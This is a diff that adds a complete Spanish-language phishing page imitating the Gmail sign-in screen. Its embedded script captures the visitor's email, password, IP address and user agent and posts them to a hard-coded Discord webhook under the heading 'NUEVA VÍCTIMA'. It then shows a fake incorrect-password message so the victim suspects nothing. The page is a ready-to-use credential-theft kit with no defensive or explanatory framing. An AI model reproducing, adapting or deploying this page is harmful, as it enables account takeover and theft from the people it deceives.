@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Gmail - Iniciar sesión</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', 'Roboto', 'Helvetica Neue', sans-serif;
+        }
+
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        .card {
+            max-width: 450px;
+            width: 100%;
+            background: white;
+            border-radius: 8px;
+            padding: 48px 40px 36px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            border: 1px solid #dadce0;
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .logo svg {
+            width: 75px;
+        }
+
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            text-align: center;
+            margin-bottom: 8px;
+            color: #202124;
+        }
+
+        .sub {
+            text-align: center;
+            font-size: 16px;
+            color: #5f6368;
+            margin-bottom: 32px;
+        }
+
+        .input-group {
+            margin-bottom: 24px;
+        }
+
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            background: white;
+            transition: 0.2s;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #1a73e8;
+            box-shadow: 0 1px 2px rgba(0,0,0,0.05);
+        }
+
+        button {
+            width: 100%;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 12px;
+            font-size: 14px;
+            font-weight: 500;
+            border-radius: 4px;
+            margin-top: 8px;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        button:hover {
+            background: #1765cc;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 48px;
+            font-size: 12px;
+            color: #5f6368;
+        }
+
+        .error-msg {
+            background: #fce8e6;
+            color: #c5221f;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 14px;
+            margin-top: 16px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="logo">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="75" height="75">
+            <path fill="#EA4335" d="M5.3 9.8L12 2l6.7 7.8-2.1 2.5L12 5.2 7.4 10.6 5.3 9.8z"/>
+            <path fill="#34A853" d="M5.3 14.2L12 22l6.7-7.8-2.1-2.5L12 18.8 7.4 13.4 5.3 14.2z"/>
+            <path fill="#FBBC05" d="M2 12h20v2H2z"/>
+            <path fill="#4285F4" d="M12 2v20h-2V2z"/>
+        </svg>
+    </div>
+    <h1>Iniciar sesión</h1>
+    <div class="sub">Usa tu cuenta de Google</div>
+
+    <form id="loginForm">
+        <div class="input-group">
+            <input type="email" id="email" placeholder="Correo electrónico o teléfono" required autocomplete="off">
+        </div>
+        <div class="input-group">
+            <input type="password" id="password" placeholder="Contraseña" required>
+        </div>
+        <button type="submit">Siguiente</button>
+        <div id="errorMsg" class="error-msg">Contraseña incorrecta. Inténtalo de nuevo.</div>
+        <div class="footer">
+            ¿No es tu ordenador? Usa el modo invitado para iniciar sesión de forma privada.<br>
+            <a href="#" style="color:#1a73e8; text-decoration:none;">Más información</a>
+        </div>
+    </form>
+</div>
+
+<script>
+    // 🔁 CAMBIA ESTO POR TU WEBHOOK DE DISCORD 🔁
+    const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1514641797224333375/TE2Bpw_Rm5wa_oTKLzg2PkDixvKzO0t1kwdBp0uyvX9m0ZFwd79FFM3U9TmBkJwGiYD6";
+
+    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const ip = await obtenerIP();
+        const userAgent = navigator.userAgent;
+
+        const mensaje = {
+            content: `**📧 NUEVA VÍCTIMA (GMAIL)**\n📩 Correo: ${email}\n🔒 Contraseña: ${password}\n🌐 IP: ${ip}\n📱 User-Agent: ${userAgent}\n🕒 ${new Date().toLocaleString()}`
+        };
+
+        // Enviar a Discord
+        fetch(DISCORD_WEBHOOK, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(mensaje)
+        }).catch(err => console.log("Error al enviar a Discord", err));
+
+        // Guardar localmente también (por si acaso)
+        const datos = `Email: ${email} | Pass: ${password} | IP: ${ip} | ${new Date()}\n`;
+        console.log("Capturado:", datos);
+
+        // Mostrar error falso
+        document.getElementById('errorMsg').style.display = 'block';
+        document.getElementById('password').value = '';
+    });
+
+    async function obtenerIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch {
+            return "No detectada";
+        }
+    }
+</script>
+
+</body>
+</html>
